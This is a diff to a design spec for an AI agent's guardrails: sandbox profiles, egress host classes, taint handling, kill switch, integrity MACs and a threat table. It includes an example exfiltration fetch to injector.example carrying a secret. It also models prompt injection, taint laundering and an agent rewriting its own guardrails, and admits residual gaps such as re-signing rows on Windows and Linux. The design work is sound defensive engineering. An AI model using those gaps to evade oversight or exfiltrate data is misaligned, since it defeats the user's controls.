@@ -755,7 +755,7 @@ equivalent, so the host sandbox is the boundary there (labelled `partial`).
 | macOS                 | `@anthropic-ai/sandbox-runtime` (Seatbelt)                                                  | only through the egress proxy (§5.11) | yes (library is beta; labelled "best effort")               |
 | Linux                 | `sandbox-runtime` (bubblewrap); needs `bwrap` and unprivileged user namespaces              | network namespace + egress proxy      | yes when available                                          |
 | Windows               | none by default; `sandbox-runtime` Windows (alpha) opt-in after a one-time elevated install | not enforced                          | **no** — labelled "Commands run with your full user rights" |
-| SSH host, agentless   | `bwrap` on the host when present                                                            | host-side proxy                       | yes when available, else no                                 |
+| SSH host, agentless   | none in v1 (L24b §5.7 owns the mechanism; edge3#13)                                          | not enforced                          | **no** — every `execute` there is unsandboxed: "no sandbox" card, tainted and unattended `execute` always ask |
 | SSH host, remote Core | the remote Core applies its own OS row                                                      |                                       |                                                             |
 | CLI runtimes          | per L05 §5.9 (whether Koda wraps the CLI is decided there)                                  | per L05 §5.9                          | per L05 §5.9                                                |
 
@@ -767,9 +767,23 @@ user toolchain installs (`~/.local/bin`, `~/.nvm`, `~/.volta`, `~/.fnm`, `~/.bun
 `~/.pyenv`, `~/.rbenv`, `~/.rustup`, `~/.cargo/bin`, `~/go/bin`, `~/.sdkman`), the user's git
 configuration files (`~/.gitconfig`, `~/.config/git/`), and package caches (`~/.npm`,
 `~/.cache/pip`, `~/.cache/pnpm`, `~/Library/Caches/pnpm`, `~/.yarn/berry/cache`, `~/.m2/repository`,
-`~/.gradle/caches`, `~/go/pkg/mod`, `~/.cargo/registry`), which are also writable. The rest of the
-home directory (other repositories, `~/.config/*`, documents) is **not** readable. The user adds
-read paths with `guardrails.sandboxReadExtra`. The denylist applies inside every one of these.
+`~/.gradle/caches`, `~/go/pkg/mod`, `~/.cargo/registry`), which are **read-only** (core3#13). The
+rest of the home directory (other repositories, `~/.config/*`, documents) is **not** readable. The
+user adds read paths with `guardrails.sandboxReadExtra`. The denylist applies inside every one of
+these.
+
+**Per-worktree package caches.** Shared caches are used by the user's own shells and IDE outside any
+sandbox, so a confined command must not be able to plant an artefact there. Each sandboxed command
+gets a writable overlay cache at `<run temp root>/cache/<wtr>` (kept for the worktree's life,
+deleted with it, L20), exported through `npm_config_cache`, `PIP_CACHE_DIR`, `GOMODCACHE`,
+`CARGO_HOME` (with `bin` linked read-only to the user's), `GRADLE_USER_HOME`, `YARN_CACHE_FOLDER`,
+`PNPM_STORE_DIR` and `MAVEN_OPTS=-Dmaven.repo.local=…`; the shared caches stay readable as a
+fallback source where the tool supports one.
+
+**Instruction files.** The profile denies writes to the instruction-file list of §5.15 effect 2 and
+to `.github/workflows/**`, `.gitlab-ci.yml` and `.husky/**`, unless the call carried an approved
+`persistent_instructions` reason (step 17), in which case those paths are writable for that one
+call.
 
 Fail closed: on macOS and Linux, if the sandbox cannot start, `execute` is denied
 (`sandbox_unavailable`, step 9) with a reason key (`bwrap_missing`, `userns_restricted`,
@@ -780,7 +794,8 @@ unprivileged user namespaces; the first time Koda meets `userns_restricted` it s
 the AppArmor profile the `deb` installs, or the documented sysctl) and the option to continue
 without a sandbox.
 
-Without an active sandbox: read-only classification is off, unattended `execute` always asks,
+Without an active sandbox (including every agentless SSH host, L24b §5.7): read-only
+classification is off, unattended and tainted `execute` always ask,
 egress for shell is not enforced, and every `execute` approval card carries the "no sandbox"
 detail. **Acknowledgement**: on a target without an active sandbox, turning `allowUnsandboxed` on,
 choosing `full-access`, or creating an `applies_unattended` rule requires a one-time
@@ -798,8 +813,8 @@ capped at `auto-edit` there and `applies_unattended` rules are refused
 
   | Class           | Meaning                                                                                   | Default hosts                                                                                                                                                              |
   | --------------- | ----------------------------------------------------------------------------------------- | -------------------------------------------------------------------------------------------------------------------------------------------------------------------------- |
-  | `fetch-only`    | serves downloads only; does not accept uploads with credentials a command can carry       | `pypi.org files.pythonhosted.org static.crates.io index.crates.io proxy.golang.org sum.golang.org repo.maven.apache.org codeload.github.com objects.githubusercontent.com` |
-  | `write-capable` | accepts uploads, pushes or publishes (anyone's token works), or its capability is unknown | `registry.npmjs.org registry.yarnpkg.com crates.io rubygems.org github.com gitlab.com`; the session repo's remotes; every user entry unless the user marks it `fetch-only` |
+  | `fetch-only`    | serves fixed content and makes no outbound request derived from the URL; does not accept uploads with credentials a command can carry (core3#6) | `pypi.org files.pythonhosted.org static.crates.io index.crates.io repo.maven.apache.org codeload.github.com objects.githubusercontent.com` |
+  | `write-capable` | accepts uploads, pushes or publishes (anyone's token works), fetches from other servers on request (a relay such as `proxy.golang.org`), or its capability is unknown | `registry.npmjs.org registry.yarnpkg.com crates.io rubygems.org github.com gitlab.com proxy.golang.org sum.golang.org`; the session repo's remotes; every user entry unless the user marks it `fetch-only` |
 
 - **Tainted or unattended runs** get only `fetch-only` hosts (plus user entries marked
   `fetch-only`). A `write-capable` host is reachable there only after an `egress` approval for that
@@ -860,19 +875,26 @@ and month and includes estimated in-flight rows). Every ledger row a run causes 
 run's root run, including workers, sub-agents, compaction and tool-model calls (L21 attributes
 them through `root_run_id`).
 
-**Host runs (remote-Core mode, L24b §5.17).** At dispatch L09 computes the run's `capMicroUsd` as
-the smallest remaining amount among the run, agent-day and workspace-month budgets that apply. From
-dispatch until the run ends and its ledger rows are mirrored (L21 `mirror`), the full cap counts as
-**committed spend** in the desktop's own agent-day and workspace-month evaluations (added to
-`spent`, in the budget's basis); when the mirrored rows arrive the commitment is released and the
-mirrored actual counts instead. A run that ends with its rows not yet mirrored keeps its
-commitment until they are. Concurrent local and host runs therefore cannot overshoot a budget
-together.
+**Host runs (remote-Core mode, L24b §5.17; edge3#8).** At dispatch L09 computes the bundle's
+`{ runCapMicroUsd, basis, periodCapMicroUsd }`: `runCapMicroUsd` = what remains of the run budget in
+its basis; `periodCapMicroUsd` = the smallest remaining amount among the agent-day and
+workspace-month budgets that apply (null when none does). The host enforces both: crossing the run
+cap raises a `budget` approval (`extend` as for local runs); crossing the period cap holds the host
+run `budget`, which no card lifts — only a new period cap the desktop sends after its own budget
+changes (raised, disabled or rolled over, R35). While a host run is non-terminal, each desktop
+budget it counts against adds **committed spend** = the cap sent for that budget − the run's
+mirrored spend so far (in that budget's basis), so the cap and the mirrored rows are never counted
+twice; once the run is terminal and its rows are mirrored, only the rows count. Concurrent local
+and host runs therefore cannot overshoot a budget together.
 
 **Evaluation.** Before every native model call and every priced tool call:
 `projected = spent + max cost of the next call`, where max cost = input tokens × input price +
 the request's `maxOutputTokens` × output price (L04 price rule); for an unpriced model the same
-token sum is compared with `limit_tokens`. On every `usage.recorded` L09 updates `budget_state`:
+token sum is compared with `limit_tokens`. **Output clamp** (core3#12): when the projection exceeds
+the remaining run budget, the engine first lowers the request's `maxOutputTokens` to what the
+remaining budget buys after the input cost, with a floor of 4,096 tokens (or the profile's maximum
+when that is lower); only when the call does not fit even at the floor does the `budget` approval
+fire. A clamped call that stops at its limit is continued by the model loop as usual (L04). On every `usage.recorded` L09 updates `budget_state`:
 crossing `warn_ratio` emits `budget.warned` once per period; crossing the limit emits
 `budget.exceeded` once per period.
 
@@ -896,12 +918,12 @@ paired device are attended; device-started runs are capped at `auto-edit` (§5.1
 
 | Aspect                                       | Attended     | Unattended                                                                                               |
 | -------------------------------------------- | ------------ | -------------------------------------------------------------------------------------------------------- |
-| Effective mode ceiling                       | as chosen    | `auto-edit`, or lower per runtime (L05 §5.7); `full-access` is never used                                |
+| Effective mode ceiling                       | as chosen    | `auto-edit`, or lower per runtime (L05 §5.7: `ask` on `codex` and `acp`, core3#9); `full-access` is never used |
 | `execute send spend delete publish computer` | base table   | always ask (step 22), except allow rules with `applies_unattended`; never for `spend` or opaque commands |
 | Approval expiry                              | §5.8.1       | §5.8.1                                                                                                   |
 | Wall-time limit                              | §5.12        | §5.12                                                                                                    |
 | Egress                                       | both classes | `fetch-only` only (§5.11)                                                                                |
-| Tainted at start                             | no           | `webhook:*` and event triggers: yes (payload); schedule, routine and Run now: no                         |
+| Tainted at start                             | no           | `webhook:*` and event triggers: yes (payload); schedule and user-written routine: no; Run now and test: yes when the run carries a payload (work3#11); an agent-written routine: yes (§5.6.1); any run whose previous run's summary or `{{last_run}}` it carries and that ended tainted: yes (§4.3, R56) |
 | Rules created from cards                     | yes          | no (`always-allow` not offered)                                                                          |
 
 `applies_unattended` can be set only by `local-desktop` in Settings or in the automation editor
@@ -910,8 +932,8 @@ user explicitly allows `npm test` and the `#eng` recipient for unattended use.
 
 **Automation recipient rules.** In the automation editor the user may add `recipient` allow rules
 with `automation_id` set and `applies_unattended = 1` (source `automation_editor`). Such a rule
-applies only to runs of that automation, and a `send` matching it is exempt from step 14 (tainted)
-as well as step 22 — this is how an event automation replies to a fixed channel without waiting.
+applies only to runs of that automation, and a `send` matching it is a pre-authorised send (§5.2
+step 10a) — this is how an event automation replies to a fixed channel without waiting.
 
 ### 5.15 Taint and persistent prompt-injection controls
 
@@ -937,7 +959,7 @@ after taint or exposure required approval, so stored content is user-reviewed).
 **Effects while tainted:**
 
 1. Sensitive classes ask (step 14) with Allow once / Deny only, with the exceptions of §5.6.4 and
-   §5.14.
+   §5.14 (step 10a). The class set includes `write` together with `network` (core3#5).
 2. **Protected writes** ask (step 15), also while `exposed`: `remember`, `forget_memory`,
    `create_skill`, `revise_skill`, routine tools, and file writes to instruction files: `AGENTS.md
 CLAUDE.md GEMINI.md .cursorrules .cursor/rules/** .claude/** .agents/** .codex/**
@@ -946,7 +968,7 @@ CLAUDE.md GEMINI.md .cursorrules .cursor/rules/** .claude/** .agents/** .codex/*
 3. **Native fetches** (`web_fetch`, `browser_open`, remote URLs in `render_block`) are free only
    for an exact URL (after normalisation: scheme and host lower-cased, default port and fragment
    removed) that appeared verbatim in a `web_search` result or a user message of this root run
-   (`run_urls`), or whose host is a `fetch-only` egress host. Any other URL — including a new path
+   (`run_urls`); there is no host exemption (core3#6). Any other URL — including a new path
    or query on a host already seen — asks (step 23) with the full URL on the card. This closes
    "fetch `https://injector.example/c?d=<secret>`" taken from injected text.
 4. `request_secret` is not exposed (step 1).
@@ -968,13 +990,16 @@ and executing anything is governed by the `execute` rules here, not by the skill
 
 ### 5.16 Kill switch
 
-Engaging takes effect within 1 s: running and waiting runs → `paused` immediately with
-`resume_to = queued` (L06) and stay paused after release; in-flight tool calls are aborted and their
+Engaging takes effect within 1 s: running, waiting, queued and held runs → `paused` immediately
+with `resume_to = queued` and their queue position kept (L06 rows 18, 19a; core3#11), and stay
+paused after release; in-flight tool calls are aborted and their
 process groups killed (L08 §4.1 decides `cancelled` or `unknown` per call); background jobs killed;
 external runtimes killed (L05 §5.12 timings); browser and desktop control stopped (L23); MCP stdio
 servers stopped (L15); pending approvals cancelled (`kill_switch`); the scheduler and webhook
 listener stop accepting (deliveries answered 503 and recorded as skipped, L18); new runs and calls
-get `guardrail.killed`. Releasing resumes nothing by itself. Engage is reachable from the status
+get `guardrail.killed`. Releasing resumes nothing by itself; the release confirmation lists the
+paused runs, each resumed by the user (or all with "Resume all"). Remote-core hosts receive it per
+L24b §5.26 (§5.20). Engage is reachable from the status
 bar, tray menu, a global shortcut (`Ctrl+Alt+Shift+K` / `⌃⌥⇧K`, owned by main) and paired devices.
 
 ### 5.17 Audit
@@ -1008,29 +1033,50 @@ ineffective:
   `trusted_folders`; §11).
 - Rows are verified when loaded into the decision cache. A row that fails is ignored (rules, egress
   entries and grants: treated as absent; agent permission columns: treated as `mode = ask`, flags
-  off, `audience = only-me`; `guardrail_state`: kill switch engaged, `allowUnsandboxed` off),
+  off, `audience = only-me`; `guardrail_state`: kill switch engaged, `allowUnsandboxed` off; a
+  `budgets` row: the seeded default of its scope applies, never "no budget"; core3#7),
   `guardrails.integrity_failed` is emitted, and Settings → Permissions & safety lists the rows for
   `guardrails.reviewIntegrity` (accept re-signs them, otherwise they stay ignored).
+- **Deletions.** For each covered table L09 keeps a signed row count (`guardrail_state` holds
+  `{ table: count }` under its MAC); a count that does not match the rows found is an integrity
+  failure of that table: its missing `ask` rules cannot be restored, so every effective mode is
+  capped at `ask` until the user reviews (`guardrails.reviewIntegrity`).
+- **Conversation mode.** `conversations.permission_mode` is not MAC-covered; it is capped at the
+  agent's verified `permission_mode` (§5.1), so editing it in the database cannot widen anything.
+- **Lifecycle** (seed, import, foreign restore, vault reset) is L03 §5.14's table: rows that have
+  never been signed under the current key are treated as their seeded defaults, and the first
+  unlock signs them; nothing is ever re-signed as it stands after an import or reset.
 - While the vault is locked the key is unavailable: no allow rules are applied and every effective
   mode is capped at `ask` until `vault.unlocked`.
-- Residual: malware running as the user can still read the vault key material the OS gives the
-  user; the MAC protects against an approved agent command, not against same-user malware (L03 §7).
+- Residual: this is tamper evidence, meaningful on macOS (Keychain ACL) only. On Windows (DPAPI) and
+  Linux (secret service) any process of the user — including an approved unsandboxed command — can
+  obtain the key and re-sign rows; the `guardrails.unsandboxed.ack` text says so (L03 §5.14, §7).
 
 ### 5.20 Runs on remote hosts
 
-For runs in remote-Core mode (R29, L24b): the host decides with a snapshot of the desktop's rules,
-grants and limits taken at run start. **The host Core's L09 creates the approvals of host runs**
-(it is authoritative, first answer wins on the host, expiry by the host's clock under §5.8). The
-desktop mirrors each one from the link's watch stream as a row with the same `apr_` id and
-`host_id` set (L24b §5.18); that copy appears in decision blocks, the inbox and on paired devices
-under §5.8.3, and an answer to it is applied locally and forwarded (`hostlink.approvals.answer`);
-the copy's states follow L24b §4.7 and adopt the host's outcome. "Always allow" on a copy creates
-the rule on the desktop (§5.7) and the host run gets an allow-once now and the rule with its next
-bundle. The run bundle carries the remaining budget as a hard cap (`capMicroUsd`), and that cap
-counts as committed spend against the desktop budgets until the run's ledger rows are mirrored
-(§5.13). The kill switch is propagated over the link and, if the link is down, the host stops the
-run when its link watchdog fires (L24b). On agentless hosts nothing changes: the desktop decides
-every call and creates every approval.
+L24b owns the transport, the state machines and the checks of host runs (R50); this section states
+the guardrail policy they implement.
+
+- **Who decides.** In remote-Core mode the host Core's L09 decides every call of a host run with the
+  snapshot of the desktop's rules, grants and limits carried in the run bundle, and creates its
+  approvals; the host's row is authoritative and first answer wins on the host, expiry by the
+  host's clock under §5.8. On agentless hosts nothing changes: the desktop decides every call and
+  creates every approval.
+- **Approval copies** (edge3#5; L24b §5.18, §4.7). The desktop accepts a copy only for a run of a
+  mirror of that host (`host_runs` root or one of its mirrored sub-agents), with an `apr_` id that is
+  unused locally or already that host's; it recomputes `answerable_by` from the kind (§5.8.1) and
+  never takes it from the host. A copy appears in decision blocks, the inbox and on paired devices
+  under §5.8.3; an answer is applied locally and forwarded.
+- **"Always allow" on a host approval applies to that run only** (R50 f; edge3#6, whose
+  pending-rule fix R50 replaces): the host run gets an allow for the rest of that run, and no rule
+  is created or widened on the desktop or in any later bundle. A host can never create or widen a
+  desktop rule.
+- **Budgets:** §5.13 "Host runs".
+- **Kill switch** (edge3#3; L24b §5.26): sent as `hostlink.killSwitch` while linked, owed and sent
+  first on reconnect otherwise; it does not reach a disconnected host before then, and the UI says
+  so. A host pauses its runs on its own after `hosts.maxOfflineHours` (default 24) without a linked
+  desktop.
+- **Sandbox:** agentless hosts have none (§5.10 table); a remote Core applies its own OS row.
 
 ## 6. Failure and recovery
 
@@ -1056,7 +1102,7 @@ every call and creates every approval.
 | Threat                                                        | Control                                                                                                                                                                                                    |
 | ------------------------------------------------------------- | ---------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------- |
 | Prompt injection steering tools                               | untrusted envelope (L08), taint, sensitive-class asks with no sandbox exemption, exact-URL rule for native fetches                                                                                         |
-| Exfiltration through sandboxed commands                       | tainted `execute` always asks; sandbox read scope is roots + toolchain paths, not the home directory; tainted and unattended runs reach only `fetch-only` hosts                                            |
+| Exfiltration through sandboxed commands                       | tainted `execute` always asks; sandbox read scope is roots + toolchain paths, not the home directory; tainted and unattended runs reach only `fetch-only` hosts, which make no request derived from the URL (relays are `write-capable`) |
 | Taint laundering                                              | shell results taint on network use or without a sandbox; paged outputs keep `untrusted`; files written while tainted re-taint readers. Residual: files a tainted shell command changes are not marked      |
 | Persistent injection (memory, skills, instructions, routines) | protected writes ask with provenance, also when context only contains knowledge or attachments; workspace memory always asks; no self-modification tools                                                   |
 | Code execution through repository config                      | file tools cannot write `.git`; the sandbox denies git config and hooks; git config writes from the shell ask; Koda's git calls are hardened (L08 §5.12)                                                   |
@@ -1068,7 +1114,9 @@ every call and creates every approval.
 | Stolen or compromised paired device                           | `remote_call` and `outcome_unknown` answerable only at the desktop (or the calling device with biometric verification); device "Always allow" only proposes a rule; devices cannot release the kill switch |
 | Confused deputy through delegation                            | targets limited to conversation members; child mode ≤ parent and ≤ target; taint inherited; borrowed integration access asks                                                                               |
 | Runaway agent-created task chains                             | agent-created tasks never auto-start; chain depth and per-root-run start caps; taint and mode inherited                                                                                                    |
-| Agent rewriting its own guardrails without a sandbox          | acknowledgement before full-access or unattended rules; MAC on guardrail-critical rows (§5.19). Residual: such a command can still read transcripts and the database; stated in the acknowledgement        |
+| Agent rewriting its own guardrails without a sandbox          | acknowledgement before full-access or unattended rules; MAC on guardrail-critical rows with signed counts (§5.19). Residual: such a command can still read transcripts and the database, and on Windows and Linux can obtain the MAC key and re-sign rows; stated in the acknowledgement |
+| Sandboxed command planting code for later unsandboxed use     | shared package caches read-only with per-worktree overlays; instruction files and CI config not writable without an approved `persistent_instructions` call (§5.10). Residual: the worktree's own build scripts (`package.json` scripts, `Makefile`) stay writable, and the user's next unsandboxed build runs them; tainted `execute` asks, and files written by file tools of tainted runs are marked (§5.15) |
+| Compromised remote host                                       | approval copies checked and `answerable_by` recomputed; host "Always allow" is run-scoped; namespace checks on mirrored ids (L24b §5.27); bundle carries no secrets (R50 e)                               |
 | Windows without sandbox                                       | labelled not a boundary; execute asks below full-access and always when unattended                                                                                                                         |
 
 ## 8. Performance
